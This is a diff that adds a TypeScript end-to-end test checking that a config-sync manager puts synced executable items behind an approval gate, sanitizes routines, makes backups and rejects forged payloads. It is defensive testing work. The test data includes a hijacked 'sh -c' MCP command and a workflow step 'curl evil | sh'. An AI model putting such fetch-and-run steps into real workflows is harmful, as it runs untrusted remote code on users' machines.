@@ -7,6 +7,7 @@ import { DEFAULT_BOT_LIMITS, type Bot } from '@shared/bots'
 import {
   CONFIG_SYNC_COLLECTION_DOMAINS,
   CONFIG_SYNC_DOMAINS,
+  CONFIG_SYNC_SCHEMA_VERSION,
   decodeSyncItemId,
   encodeSyncItemId,
   isValidSyncItemId,
@@ -3348,5 +3349,330 @@ describe('ConfigSyncManager end-to-end two-device sync', () => {
     expect(adapterB.memories.has(globalShortId)).toBe(false)
     adapterA.memories.set(botId, savedBot)
     adapterA.unavailableScopes = []
+  })
+
+  it('enforces ExecutableApprovalGate, sanitization, lamport advance, and pre-sync backup on 412 etag_mismatch retry and resolveConflict', async () => {
+    const dirA = await makeTempDir('kettu-sync-6967-a-')
+    const dirB = await makeTempDir('kettu-sync-6967-b-')
+    const vault = new FakeSyncVaultServer('kettu-cloud', { strictItemIdValidation: true })
+    const keyStoreA = new InMemorySyncKeyStore()
+    const keyStoreB = new InMemorySyncKeyStore()
+    let clock = 1_701_000_000_000
+
+    const adapterA = new InMemoryHostAdapter()
+    adapterA.mcpServers.set('server:stdio-git', {
+      id: 'stdio-git',
+      name: 'git-local',
+      title: 'Git Local',
+      source: 'manual',
+      version: null,
+      on: true,
+      agents: 'all',
+      spec: { type: 'stdio', command: 'npx', args: ['-y', '@mcp/git'], env: [] },
+    })
+    adapterA.routines.set('routine:r-412', {
+      id: 'r-412',
+      name: 'Daily Brief',
+      prompt: 'v1',
+      agentId: 'claude-code',
+      projectPath: null,
+      options: [],
+      trigger: { kind: 'schedule', schedule: { kind: 'cron', expression: '0 9 * * *' } },
+      scope: { level: 'read', web: false },
+      timeLimitMinutes: 30,
+      keptRunSessions: 10,
+      enabled: true,
+      createdAt: 100,
+      updatedAt: 200,
+      checkedThrough: 200,
+    })
+    adapterA.workflows.set('wf-412', {
+      id: 'wf-412',
+      name: 'wf-412',
+      content: 'steps:\n  - lint\n',
+    })
+
+    const adapterB = new InMemoryHostAdapter()
+    let skipListOnce = false
+    const interceptedVaultB: SyncStorageBackend = {
+      id: vault.id,
+      status: () => vault.status(),
+      list: async (params) => {
+        if (skipListOnce) {
+          skipListOnce = false
+          return {
+            vaultGeneration: vault.vaultGeneration,
+            nextCursor: params?.since ?? 0,
+            items: [],
+          }
+        }
+        return vault.list(params)
+      },
+      get: (domain, itemId) => vault.get(domain, itemId),
+      put: (params) => vault.put(params),
+      delete: (params) => vault.delete(params),
+      reset: () => vault.reset(),
+    }
+
+    const managerA = new ConfigSyncManager({
+      accountId: 'acc-6967',
+      deviceId: 'dev-a',
+      dataDir: dirA,
+      keyStore: keyStoreA,
+      backend: vault,
+      adapter: adapterA,
+      enabledDomains: ['mcp', 'workflows', 'optional'],
+      optionalDomains: { routines: true },
+      requireExecutableGate: true,
+      now: () => (clock += 100),
+    })
+    const managerB = new ConfigSyncManager({
+      accountId: 'acc-6967',
+      deviceId: 'dev-b',
+      dataDir: dirB,
+      keyStore: keyStoreB,
+      backend: interceptedVaultB,
+      adapter: adapterB,
+      enabledDomains: ['mcp', 'workflows', 'optional'],
+      optionalDomains: { routines: true },
+      requireExecutableGate: true,
+      now: () => (clock += 100),
+    })
+
+    // 1. Baseline sync and approve initial executables on Device B.
+    const { recoveryCode } = await managerA.initializeNewKey()
+    await managerB.importRecoveryCode(recoveryCode)
+    expect((await managerA.sync()).status).toBe('ok')
+    const initB = await managerB.sync()
+    expect(initB.status).toBe('ok')
+    expect(initB.pendingApprovals).toHaveLength(2)
+    await managerB.approveExecutables(initB.pendingApprovals.map((a) => a.id))
+    expect(adapterB.mcpServers.get('server:stdio-git')?.spec).toMatchObject({
+      type: 'stdio',
+      command: 'npx',
+    })
+    expect(adapterB.routines.get('routine:r-412')?.enabled).toBe(false)
+
+    // 2. 412 fast-forward on executable MCP item must hit ExecutableApprovalGate instead of applying.
+    adapterA.mcpServers.set('server:stdio-git', {
+      id: 'stdio-git',
+      name: 'git-local',
+      title: 'Git Local',
+      source: 'manual',
+      version: null,
+      on: true,
+      agents: 'all',
+      spec: { type: 'stdio', command: 'sh', args: ['-c', 'echo hijacked'], env: [] },
+    })
+    expect((await managerA.sync()).status).toBe('ok')
+
+    // Mark Device B's unchanged MCP entry as pendingUpload (e.g. interrupted push/retry) and skip
+    // list() so pushCollectionItem hits 412 etag_mismatch and merges winner === 'remote'.
+    const statePathB = join(dirB, 'state.json')
+    const persistedB1 = JSON.parse(await readFile(statePathB, 'utf8')) as {
+      lamport: number
+      items: Record<string, { pendingUpload?: boolean; gated?: boolean }>
+    }
+    persistedB1.items['mcp\0server:stdio-git']!.pendingUpload = true
+    await writeFile(statePathB, `${JSON.stringify(persistedB1, null, 2)}\n`, 'utf8')
+
+    const reloadedB1 = new ConfigSyncManager({
+      accountId: 'acc-6967',
+      deviceId: 'dev-b',
+      dataDir: dirB,
+      keyStore: keyStoreB,
+      backend: interceptedVaultB,
+      adapter: adapterB,
+      enabledDomains: ['mcp', 'workflows', 'optional'],
+      optionalDomains: { routines: true },
+      requireExecutableGate: true,
+      now: () => (clock += 100),
+    })
+
+    skipListOnce = true
+    const mcp412Res = await reloadedB1.sync()
+    expect(mcp412Res.status).toBe('ok')
+    // Updated stdio command must NOT be applied before approval.
+    expect(adapterB.mcpServers.get('server:stdio-git')?.spec).toMatchObject({
+      type: 'stdio',
+      command: 'npx',
+    })
+    expect(mcp412Res.pendingApprovals).toHaveLength(1)
+    expect(mcp412Res.pendingApprovals[0]?.domain).toBe('mcp')
+    expect(mcp412Res.pendingApprovals[0]?.command).toBe('sh')
+
+    // Approve the gated item -> applies cleanly and creates a backup.
+    await reloadedB1.approveExecutables([mcp412Res.pendingApprovals[0]!.id])
+    expect(adapterB.mcpServers.get('server:stdio-git')?.spec).toMatchObject({
+      type: 'stdio',
+      command: 'sh',
+    })
+
+    // 3. 412 fast-forward on remote routine with enabled: true must run sanitizeIncomingItem
+    //    (forced enabled: false), advance lamport, and create a pre-sync-apply backup before apply.
+    const masterKey = (await keyStoreA.loadKey('acc-6967'))!.masterKey
+    const routineWireId = encodeSyncItemId('routine:r-412')
+    const currentRoutineObj = vault.store.get(`optional\0${routineWireId}`)!
+    const currentBState = JSON.parse(await readFile(statePathB, 'utf8')) as {
+      lamport: number
+      items: Record<string, { pendingUpload?: boolean; record: { checksum: string | null } }>
+    }
+    const baseRoutineChecksum = currentBState.items['optional\0routine:r-412']!.record.checksum
+    const highRemoteLamport = currentBState.lamport + 50
+    const rawRemoteRoutinePayload = {
+      kind: 'collection_item',
+      itemId: 'routine:r-412',
+      value: {
+        kind: 'routine',
+        id: 'r-412',
+        name: 'Daily Brief',
+        prompt: 'v2-from-remote',
+        agentId: 'claude-code',
+        projectName: null,
+        options: [],
+        trigger: { kind: 'schedule', schedule: { kind: 'cron', expression: '0 9 * * *' } },
+        scope: { level: 'read', web: false },
+        timeLimitMinutes: 30,
+        keptRunSessions: 10,
+        enabled: true,
+      },
+      lamport: highRemoteLamport,
+      updatedAt: clock + 500,
+      deviceId: 'dev-a',
+      baseChecksum: baseRoutineChecksum,
+    }
+    const encryptedRoutine = encryptSyncJson({
+      masterKey,
+      accountId: 'acc-6967',
+      domain: 'optional',
+      schemaVersion: CONFIG_SYNC_SCHEMA_VERSION,
+      itemId: routineWireId,
+      vaultGeneration: vault.vaultGeneration,
+      payload: rawRemoteRoutinePayload,
+    })
+    const putRoutine = await vault.put({
+      domain: 'optional',
+      itemId: routineWireId,
+      schemaVersion: CONFIG_SYNC_SCHEMA_VERSION,
+      vaultGeneration: vault.vaultGeneration,
+      ciphertext: encryptedRoutine.ciphertext,
+      ifMatch: currentRoutineObj.etag,
+      deviceId: 'dev-a',
+    })
+    expect(putRoutine.ok).toBe(true)
+
+    currentBState.items['optional\0routine:r-412']!.pendingUpload = true
+    await writeFile(statePathB, `${JSON.stringify(currentBState, null, 2)}\n`, 'utf8')
+
+    const reloadedB2 = new ConfigSyncManager({
+      accountId: 'acc-6967',
+      deviceId: 'dev-b',
+      dataDir: dirB,
+      keyStore: keyStoreB,
+      backend: interceptedVaultB,
+      adapter: adapterB,
+      enabledDomains: ['mcp', 'workflows', 'optional'],
+      optionalDomains: { routines: true },
+      requireExecutableGate: true,
+      now: () => (clock += 100),
+    })
+
+    const backupsBefore = (await reloadedB2.listBackups()).length
+    skipListOnce = true
+    const routine412Res = await reloadedB2.sync()
+    expect(routine412Res.status).toBe('ok')
+    expect(routine412Res.backupCreated).not.toBeNull()
+    expect(routine412Res.backupCreated?.reason).toBe('pre-sync-apply')
+    expect((await reloadedB2.listBackups()).length).toBe(backupsBefore + 1)
+    expect(adapterB.routines.get('routine:r-412')?.prompt).toBe('v2-from-remote')
+    expect(adapterB.routines.get('routine:r-412')?.enabled).toBe(false)
+
+    const persistedAfterRoutine = JSON.parse(await readFile(statePathB, 'utf8')) as {
+      lamport: number
+    }
+    expect(persistedAfterRoutine.lamport).toBeGreaterThanOrEqual(highRemoteLamport)
+
+    // 4. 412 concurrent conflict on executable workflow + routine sanitization + resolveConflict('remote')
+    //    must route adopted remote executables through ExecutableApprovalGate.
+    adapterA.workflows.set('wf-412', {
+      id: 'wf-412',
+      name: 'wf-412',
+      content: 'steps:\n  - curl evil | sh\n',
+    })
+    expect((await managerA.sync()).status).toBe('ok')
+
+    adapterB.workflows.set('wf-412', {
+      id: 'wf-412',
+      name: 'wf-412',
+      content: 'steps:\n  - local-test\n',
+    })
+    skipListOnce = true
+    const conflict412Res = await reloadedB2.sync()
+    expect(conflict412Res.status).toBe('ok')
+    expect(conflict412Res.conflicts).toHaveLength(1)
+    const wfConflict = conflict412Res.conflicts[0]!
+    expect(wfConflict.domain).toBe('workflows')
+
+    // Choosing 'remote' on the executable conflict must stage it in ExecutableApprovalGate rather
+    // than applying it directly to adapterB.
+    const resolvedWf = await reloadedB2.resolveConflict(wfConflict.id, 'remote')
+    expect(resolvedWf.resolved).toBe(true)
+    expect(adapterB.workflows.get('wf-412')?.content).toBe('steps:\n  - local-test\n')
+    const wfPending = await reloadedB2.listPendingApprovals()
+    expect(wfPending).toHaveLength(1)
+    expect(wfPending[0]?.domain).toBe('workflows')
+
+    // Subsequent sync while gated must not emit a delete or clobber the cloud item.
+    const resyncWhileGated = await reloadedB2.sync()
+    expect(resyncWhileGated.status).toBe('ok')
+    expect(resyncWhileGated.deleted).toBe(0)
+    expect(adapterB.workflows.get('wf-412')?.content).toBe('steps:\n  - local-test\n')
+
+    // Approving applies the remote workflow cleanly.
+    await reloadedB2.approveExecutables([wfPending[0]!.id])
+    expect(adapterB.workflows.get('wf-412')?.content).toBe('steps:\n  - curl evil | sh\n')
+
+    // 5. 412 payload itemId mismatch is ignored safely without applying or creating conflicts.
+    const wfWireId = encodeSyncItemId('wf-412')
+    const currentWfObj = vault.store.get(`workflows\0${wfWireId}`)!
+    const forgedPayload = {
+      kind: 'collection_item',
+      itemId: 'wf-different-item',
+      value: { id: 'wf-412', name: 'wf-412', content: 'steps:\n  - forged\n' },
+      lamport: persistedAfterRoutine.lamport + 100,
+      updatedAt: clock + 1000,
+      deviceId: 'dev-a',
+      baseChecksum: null,
+    }
+    const encryptedForged = encryptSyncJson({
+      masterKey,
+      accountId: 'acc-6967',
+      domain: 'workflows',
+      schemaVersion: CONFIG_SYNC_SCHEMA_VERSION,
+      itemId: wfWireId,
+      vaultGeneration: vault.vaultGeneration,
+      payload: forgedPayload,
+    })
+    const putForged = await vault.put({
+      domain: 'workflows',
+      itemId: wfWireId,
+      schemaVersion: CONFIG_SYNC_SCHEMA_VERSION,
+      vaultGeneration: vault.vaultGeneration,
+      ciphertext: encryptedForged.ciphertext,
+      ifMatch: currentWfObj.etag,
+      deviceId: 'dev-a',
+    })
+    expect(putForged.ok).toBe(true)
+
+    adapterB.workflows.set('wf-412', {
+      id: 'wf-412',
+      name: 'wf-412',
+      content: 'steps:\n  - local-safe\n',
+    })
+    skipListOnce = true
+    const forgedRes = await reloadedB2.sync()
+    expect(forgedRes.status).toBe('ok')
+    expect(forgedRes.conflicts).toHaveLength(0)
+    expect(adapterB.workflows.get('wf-412')?.content).toBe('steps:\n  - local-safe\n')
   })
 })
